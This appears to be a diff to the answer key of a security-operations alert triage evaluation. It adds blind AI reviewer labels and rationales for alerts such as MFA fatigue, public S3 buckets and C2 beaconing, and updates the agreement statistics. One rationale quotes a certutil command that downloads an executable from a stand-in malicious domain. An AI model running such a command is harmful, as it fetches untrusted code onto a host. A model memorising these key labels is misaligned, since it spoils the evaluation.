@@ -120,7 +120,22 @@
     "priority": "informational",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_23",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": false,
+    "key_at_review": {
+     "priority": "informational",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "svc-patch ran a command as root via sudo on app-11 with rule_level 3, scheduled_maintenance true and change_ticket CHG-2201. This is consistent with authorised patching.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "wz_sudo_unknown_user_shell": {
    "source": "wazuh",
@@ -432,7 +447,22 @@
     "priority": "low",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_12",
+    "priority": "low",
+    "verdict": "benign_true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "Wazuh found a critical CVE (cvss 9.1) on lab-vm-03, but the asset has criticality 10, internet_facing is false and a patch is available. This is a real exposure but not malicious activity, so it is a patching item rather than an incident.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "wz_sca_benchmark": {
    "source": "wazuh",
@@ -768,7 +798,22 @@
     "priority": "high",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_03",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": false,
+    "key_at_review": {
+     "priority": "high",
+     "verdict": "true_positive"
+    },
+    "rationale": "On ws-130 (user karl), the command line 'certutil -urlcache -f http://update-cdn.example/a.exe a.exe' is LOLBin ingress tool transfer (T1105/T1218). Wazuh rule_level is 11 and the domain update-cdn.example matches an intel indicator. No later execution or spread is shown, so not critical.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "wz_lolbin_certutil_certs": {
    "source": "wazuh",
@@ -886,9 +931,24 @@
    },
    "final": {
     "priority": "low",
-    "verdict": "benign_true_positive"
+    "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": true,
+   "third_pass": {
+    "status": "adopted_reviewer",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_25",
+    "priority": "low",
+    "verdict": "insufficient_evidence",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "A USB storage device was mounted on ws-155 (user lena, criticality 25, rule_level 4). The T1052.001 tag is only a possibility, since there is no file-copy evidence, DLP hit or policy context showing whether USB use is authorised.",
+    "resolution": "Verdict adopted: the key called it benign_true_positive (authorised), but nothing in the input says USB use is authorised; with no policy context or file-copy evidence the honest verdict is insufficient_evidence. Priority stays low."
+   }
   },
   "wz_partial_no_entities": {
    "source": "wazuh",
@@ -936,7 +996,22 @@
     "priority": "low",
     "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_24",
+    "priority": "low",
+    "verdict": "insufficient_evidence",
+    "confidence": "low",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "insufficient_evidence"
+    },
+    "rationale": "An 'Unknown decoder event' from srv-x-01 has null severity_native, no fields, no technique and no asset context, so it cannot be assessed. Check the Wazuh decoder coverage. Informational is arguable.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "el_proc_inject_lsass": {
    "source": "elastic",
@@ -1080,7 +1155,22 @@
     "priority": "medium",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "contested",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_11",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "medium",
+     "verdict": "true_positive"
+    },
+    "rationale": "winword.exe spawned a command shell on ws-220 (user pia, source_risk_score 47). This is a strong indicator of malicious macro or document execution (T1204.002/T1059.003). The child command line and any follow-on activity are missing, which lowers confidence. Some would rate it medium.",
+    "resolution": "Crosses the High boundary. Word spawning a shell is a classic initial-execution signal (reviewer: high, conf medium) but there is no command line, network or follow-on activity (key: medium). Genuinely arguable; key kept."
+   }
   },
   "el_installer_spawns_cmd": {
    "source": "elastic",
@@ -1104,7 +1194,22 @@
     "priority": "informational",
     "verdict": "false_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "minor_difference",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_05",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "informational",
+     "verdict": "false_positive"
+    },
+    "rationale": "A signed setup.exe (binary_signed true) spawned cmd on ws-221, with source_risk_score 21 and structured change_ticket CHG-2260. This fits authorised software installation. The child command line is missing, so confidence is medium and low priority is also reasonable.",
+    "resolution": "Verdict wording only (false_positive vs benign_true_positive) on an authorised install; key kept."
+   }
   },
   "el_defender_disabled": {
    "source": "elastic",
@@ -1176,7 +1281,22 @@
     "priority": "medium",
     "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_26",
+    "priority": "medium",
+    "verdict": "insufficient_evidence",
+    "confidence": "low",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "medium",
+     "verdict": "insufficient_evidence"
+    },
+    "rationale": "Elastic's ML flagged an anomalous process for svc-app on app-srv-08 (criticality 60, anomaly_score 0.82, source_risk_score 50). The process name, command line and parent are all missing, so it cannot be determined whether this is malicious. It needs review on a moderately important server.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "el_ml_anomalous_dev": {
    "source": "elastic",
@@ -1269,10 +1389,25 @@
     "resolution": "Priorities differ without crossing the High boundary; first pass kept (affects per-class metrics only)."
    },
    "final": {
-    "priority": "low",
+    "priority": "informational",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": true,
+   "third_pass": {
+    "status": "adopted_reviewer",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_27",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": false,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "This event is a response action (event_type response_action): soc-l2 started host isolation on ws-240, with source_risk_score 10. It records SOC containment, not malicious activity. The incident that prompted the isolation is tracked separately and is not in evidence here.",
+    "resolution": "Adopted: the event is a SOC response-action record (soc-l2 isolating a host), not detected activity; informational. The reviewer was confident (high)."
+   }
   },
   "el_malware_prevented_pua": {
    "source": "elastic",
@@ -1488,7 +1623,22 @@
     "priority": "informational",
     "verdict": "false_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "minor_difference",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_08",
+    "priority": "low",
+    "verdict": "benign_true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "informational",
+     "verdict": "false_positive"
+    },
+    "rationale": "Impossible-travel login for ned, but vpn_exit is true, mfa_enabled is true, privileged is false and user criticality is 25. The VPN egress explains the geo jump. Informational would also be reasonable.",
+    "resolution": "Informational vs low for a VPN-explained geo jump, and false_positive vs benign_true_positive; key kept."
+   }
   },
   "id_travel_exec_trip": {
    "source": "identity",
@@ -1536,7 +1686,22 @@
     "priority": "high",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_07",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "high",
+     "verdict": "true_positive"
+    },
+    "rationale": "User pat denied 21 MFA pushes (failed_auth_count 21), then approved one and signed in 9 minutes later from the same IP 192.0.2.161 with anomaly_score 0.8. This is the classic MFA-fatigue pattern (T1621 then T1078) and means the account is likely compromised. Critical is arguable because the takeover may already be complete, but the user's criticality is moderate (45).",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "id_mfa_single_deny": {
    "source": "identity",
@@ -1680,7 +1845,22 @@
     "priority": "high",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_06",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "high",
+     "verdict": "true_positive"
+    },
+    "rationale": "Privileged account admin-ktan disabled a conditional access policy on tenant-policies (criticality 95) from 192.0.2.162. This weakens authentication controls (T1556) and there is no change ticket or authorized_change flag. It could be an admin action without a ticket, but missing authorisation means it needs prompt investigation. Critical is possible if the account turns out to be compromised.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "id_ca_policy_change_ticket": {
    "source": "identity",
@@ -1726,9 +1906,24 @@
    },
    "final": {
     "priority": "medium",
-    "verdict": "true_positive"
+    "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": true,
+   "third_pass": {
+    "status": "adopted_reviewer",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_28",
+    "priority": "medium",
+    "verdict": "insufficient_evidence",
+    "confidence": "low",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "medium",
+     "verdict": "true_positive"
+    },
+    "rationale": "rita signed in successfully over legacy authentication from 192.0.2.163 with mfa_enabled false, which bypasses MFA and is a common credential-abuse path (T1078). There are no failed attempts, no intel match and no follow-on activity to confirm misuse, but the sign-in warrants review. Low is arguable.",
+    "resolution": "Verdict adopted: the first-pass rationale said MFA was enforced for the user, which the input does not state (only mfa_enabled=false). Legacy-protocol sign-in warrants review (medium) but malicious intent is not shown, so insufficient_evidence."
+   }
   },
   "id_service_account_interactive": {
    "source": "identity",
@@ -2208,7 +2403,22 @@
     "priority": "high",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "contested",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_14",
+    "priority": "critical",
+    "verdict": "true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "high",
+     "verdict": "true_positive"
+    },
+    "rationale": "Within 4 minutes, dev-dan, from external IP 192.0.2.122, listed roles (T1087.004), created a role with AdministratorAccess attached (T1098.003) and assumed it (T1078.004). That is privilege escalation to full admin in account 111122223333 (criticality 90). There is no change ticket, and the same identity made a prod bucket public in case_02. This amounts to a cloud admin takeover, though some would rate it high.",
+    "resolution": "Both labels are in the High-or-above group; this affects Critical recall only. Privilege escalation to AdministratorAccess within minutes with no ticket (reviewer: critical, conf high), but the reviewer also drew on another case involving the same identity, which a per-alert analyst would not have. Key (high) kept."
+   }
   },
   "ch_benign_deploy_burst": {
    "source": "k8s_audit",
@@ -2376,7 +2586,22 @@
     "priority": "low",
     "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_30",
+    "priority": "low",
+    "verdict": "insufficient_evidence",
+    "confidence": "low",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "insufficient_evidence"
+    },
+    "rationale": "A generic 'Endpoint alert' has severity_native critical but source_risk_score 5, and there are no entities, fields or techniques. The signals contradict each other and nothing identifies a host or behaviour, so it cannot be triaged without source enrichment. Medium is arguable because of the native critical severity.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "np_duplicate_flood": {
    "source": "wazuh",
@@ -2424,7 +2649,22 @@
     "priority": "low",
     "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_20",
+    "priority": "low",
+    "verdict": "insufficient_evidence",
+    "confidence": "low",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "insufficient_evidence"
+    },
+    "rationale": "A generic 'Proxy event' for ws-540 has only opaque vendor fields (vendor_a, vendor_b), no destination, no technique and no intel. Native severity is medium, but nothing in the event can be assessed, so the parser or field mapping should be checked.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "np_late_arriving_pair": {
    "source": "identity",
@@ -2448,7 +2688,22 @@
     "priority": "medium",
     "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "contested",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_29",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "medium",
+     "verdict": "insufficient_evidence"
+    },
+    "rationale": "User ziv signed in successfully from 198.51.100.77, which matches an intel indicator. A successful authentication from known-bad infrastructure suggests the account is compromised. There is no other context (MFA, follow-on activity, indicator type), which lowers confidence. Some would rate it medium.",
+    "resolution": "Crosses the High boundary. A successful sign-in from an address the feed lists at confidence 0.55 as a spray source (reviewer: high/true_positive) versus the key's medium/insufficient_evidence because MFA, prior failures and follow-on activity are all absent. Arguable; key kept. The first-pass note about a late-arriving failure burst described something not visible in the input."
+   }
   },
   "np_expired_intel_ip": {
    "source": "proxy",
@@ -2520,7 +2775,22 @@
     "priority": "informational",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_13",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "informational",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "sre-oncall created pods/exec in the checkout namespace from internal 10.20.4.8, with authorized_change true and incident ticket INC-5521. This fits on-call troubleshooting. Some would rate it low because the target is k8s-prod-cluster (criticality 90).",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "k8s_privileged_pod": {
    "source": "k8s_audit",
@@ -2568,7 +2838,22 @@
     "priority": "informational",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_21",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "informational",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "kube-system:platform-deployer updated a privileged daemonset in kube-system (typical of CNI or node agents) from internal 10.20.1.5, with authorized_change true and change_ticket CHG-2300. Low is arguable given k8s-prod-cluster criticality 90.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "k8s_cluster_admin_binding": {
    "source": "k8s_audit",
@@ -2616,7 +2901,22 @@
     "priority": "informational",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "minor_difference",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_16",
+    "priority": "low",
+    "verdict": "benign_true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "informational",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "The bootstrap service account (system:serviceaccount:platform:bootstrap) created a cluster-admin clusterrolebinding from internal 10.20.1.6, with authorized_change true and change_ticket CHG-2310. It looks sanctioned, but a new cluster-admin grant on k8s-prod-cluster (criticality 95) deserves a glance to confirm the binding subject matches the ticket.",
+    "resolution": "Informational vs low: a sanctioned cluster-admin grant under a ticket still merits a glance; key kept (it does not page either way)."
+   }
   },
   "k8s_secrets_list_all": {
    "source": "k8s_audit",
@@ -2901,10 +3201,25 @@
     "resolution": "Priorities differ without crossing the High boundary; first pass kept (affects per-class metrics only)."
    },
    "final": {
-    "priority": "low",
+    "priority": "informational",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": true,
+   "third_pass": {
+    "status": "adopted_reviewer",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_18",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": false,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "kube-system:token-controller created serviceaccounts/token from internal 10.20.0.3, which is normal control-plane behaviour. The native severity is info and no suspicious context is present.",
+    "resolution": "Adopted: a control-plane token controller creating a service-account token is routine; informational, not low. The reviewer was confident (high) and did not mark it contested."
+   }
   },
   "k8s_partial_no_user": {
    "source": "k8s_audit",
@@ -2928,7 +3243,22 @@
     "priority": "low",
     "verdict": "insufficient_evidence"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_22",
+    "priority": "low",
+    "verdict": "insufficient_evidence",
+    "confidence": "low",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "insufficient_evidence"
+    },
+    "rationale": "A k8s pods delete has no user, source IP, namespace or asset (empty entities). Pod deletion is usually routine, but missing attribution means it cannot be judged, so check audit log completeness.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "k8s_sandbox_egress_unlisted": {
    "source": "k8s_audit",
@@ -3168,7 +3498,22 @@
     "priority": "high",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_02",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "high",
+     "verdict": "true_positive"
+    },
+    "rationale": "dev-dan ran PutBucketAcl public-read on customer-exports-prod (criticality 90, customer data) from external IP 192.0.2.122. There is no change ticket or authorized_change flag, so this is a likely data-exposure path (T1530). It is not yet confirmed exfiltration, but critical is arguable. The same user and IP appear in the admin privilege-escalation chain in case_14.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "cl_s3_public_static_site": {
    "source": "cloud",
@@ -3264,7 +3609,22 @@
     "priority": "high",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_15",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "high",
+     "verdict": "true_positive"
+    },
+    "rationale": "ops-admin deleted the GuardDuty detector (DeleteDetector, T1562.008) in account 111122223333 (criticality 95) from 192.0.2.121, with no change ticket or authorized_change. Turning off security monitoring is a serious defense-evasion signal. No confirmed prior compromise is shown, so not critical, but critical is arguable.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "cl_cross_account_assume": {
    "source": "cloud",
@@ -3312,7 +3672,22 @@
     "priority": "informational",
     "verdict": "benign_true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_10",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": false,
+    "key_at_review": {
+     "priority": "informational",
+     "verdict": "benign_true_positive"
+    },
+    "rationale": "Role creation and policy changes (CreateRole, PutRolePolicy, AttachRolePolicy) came from the assumed-role terraform-ci/run-882 on internal IP 10.40.2.9. All three events carry authorized_change true and change_ticket CHG-2360, which is consistent with a sanctioned IaC pipeline run.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "cl_s3_getobject_bulk_newip": {
    "source": "cloud",
@@ -3384,7 +3759,22 @@
     "priority": "low",
     "verdict": "insufficient_evidence"
    },
-   "changed_after_review": true
+   "changed_after_review": true,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_19",
+    "priority": "low",
+    "verdict": "insufficient_evidence",
+    "confidence": "low",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "insufficient_evidence"
+    },
+    "rationale": "finance-gwen logged in to the AWS console from 192.0.2.124 with mfa_enabled true, impossible_travel false and a moderate anomaly_score of 0.5. There is nothing clearly malicious, but no baseline or follow-on activity is provided to confirm the login is benign. Medium is arguable given the finance role.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "cl_ec2_keypair_import": {
    "source": "cloud",
@@ -3528,7 +3918,22 @@
     "priority": "high",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "agree",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_09",
+    "priority": "high",
+    "verdict": "true_positive",
+    "confidence": "high",
+    "reviewer_marked_contested": false,
+    "key_at_review": {
+     "priority": "high",
+     "verdict": "true_positive"
+    },
+    "rationale": "ws-310 sends regular POSTs every 60s to 203.0.113.45 (http_status 200, anomaly_score 0.9), and that IP matches an intel indicator. A second event confirms process-level periodic connections. This is likely HTTP C2 beaconing (T1071.001). There is no evidence yet of spread or exfiltration.",
+    "resolution": "Both gave the same priority and verdict."
+   }
   },
   "px_dga_domains": {
    "source": "proxy",
@@ -3624,7 +4029,22 @@
     "priority": "low",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "contested",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_04",
+    "priority": "medium",
+    "verdict": "true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "true_positive"
+    },
+    "rationale": "ws-314 (user sam, criticality 30) asked for intel-listed update-cdn.example and the proxy blocked it (403, malware category). The block worked, but the host should be checked for whatever started the request: the same domain served a payload via certutil in case_03. The process context is missing. Some would rate it low because it was blocked.",
+    "resolution": "Key low (the proxy block worked) versus reviewer medium (check what started the request). The reviewer used another case's context. Arguable; key kept."
+   }
   },
   "px_software_update_cdn": {
    "source": "proxy",
@@ -3720,7 +4140,22 @@
     "priority": "low",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "contested",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_17",
+    "priority": "medium",
+    "verdict": "true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "true_positive"
+    },
+    "rationale": "User wes on ws-318 tried to reach the credential-phishing lookalike login-secure-acme.example, which matches an intel indicator. The proxy blocked it (403, phishing category). Review whether credentials were entered by another path and which other users got the lure. Low is arguable because the request was blocked.",
+    "resolution": "Key low (blocked, nothing loaded) versus reviewer medium (a click on an intel-listed credential-phishing domain: check other recipients). The reviewer itself said low is arguable. Key kept."
+   }
   },
   "px_base64_param": {
    "source": "proxy",
@@ -3864,7 +4299,22 @@
     "priority": "low",
     "verdict": "true_positive"
    },
-   "changed_after_review": false
+   "changed_after_review": false,
+   "third_pass": {
+    "status": "contested",
+    "reviewer": "blind-reviewer-3 (AI, independent context)",
+    "case": "case_01",
+    "priority": "informational",
+    "verdict": "benign_true_positive",
+    "confidence": "medium",
+    "reviewer_marked_contested": true,
+    "key_at_review": {
+     "priority": "low",
+     "verdict": "true_positive"
+    },
+    "rationale": "Proxy sees a port/URL sweep (T1595) from external 192.0.2.150. Every request returned http_status 404, there is no intel match and no internal asset is involved, so this is routine internet scanning noise. Some analysts would rate it low.",
+    "resolution": "Key low versus reviewer informational for routine internet scanning (reviewer itself noted some analysts would say low). Key kept."
+   }
   },
   "px_partial_domain_only": {
    "source": "proxy",
@@ -3915,7 +4365,7 @@
    "changed_after_review": false
   }
  },
- "reviewers": "independent MODEL reviewers (not human analysts), blind to labels, rationales and engine output; ids were opaque",
+ "reviewers": "AI reviewers only, all blind to labels and rationales: three model reviewers who each covered a third of the 163 scenarios (blind-model-reviewer-1..3) and blind-reviewer-3 (AI, independent context) over a 30-scenario sample. NO HUMAN has reviewed this set.",
  "agreement": {
   "scenarios": 163,
   "priority_exact": 111,
@@ -3934,13 +4384,38 @@
    "input_clarified": 2
   },
   "labels_changed_after_review": [
+   "cl_console_login_new_geo",
+   "el_host_isolated_by_edr",
+   "id_legacy_auth",
+   "k8s_sa_token_request",
    "wz_linux_cron_unknown",
-   "cl_console_login_new_geo"
+   "wz_usb_mount"
   ],
   "inputs_clarified_after_review_not_rereviewed": [
    "k8s_exec_prod_unknown_sa",
    "px_large_upload_unknown"
   ],
-  "caveat": "Agreement with a model reviewer is a consistency check, not ground truth. Real credibility needs human analysts labelling a sample blind."
+  "caveat": "Agreement with AI reviewers is a consistency check, not ground truth. NO HUMAN has reviewed this set; real credibility needs human analysts labelling a sample blind.",
+  "third_pass": {
+   "n": 30,
+   "priority_exact": 20,
+   "priority_within_one": 30,
+   "high_vs_not_agree": 28,
+   "verdict_exact": 24,
+   "malicious_vs_not_agree": 27,
+   "kappa_priority": 0.548,
+   "kappa_verdict": 0.706,
+   "blind_higher_than_key": 7,
+   "blind_lower_than_key": 3,
+   "reviewer": "blind-reviewer-3 (AI, independent context)",
+   "by_status": {
+    "agree": 17,
+    "adopted_reviewer": 4,
+    "contested": 6,
+    "minor_difference": 3
+   },
+   "sampling": "30 scenarios, 5 per source, chosen by hash (supervisor)",
+   "files": "evals/answers/blind-review-3/"
+  }
  }
 }
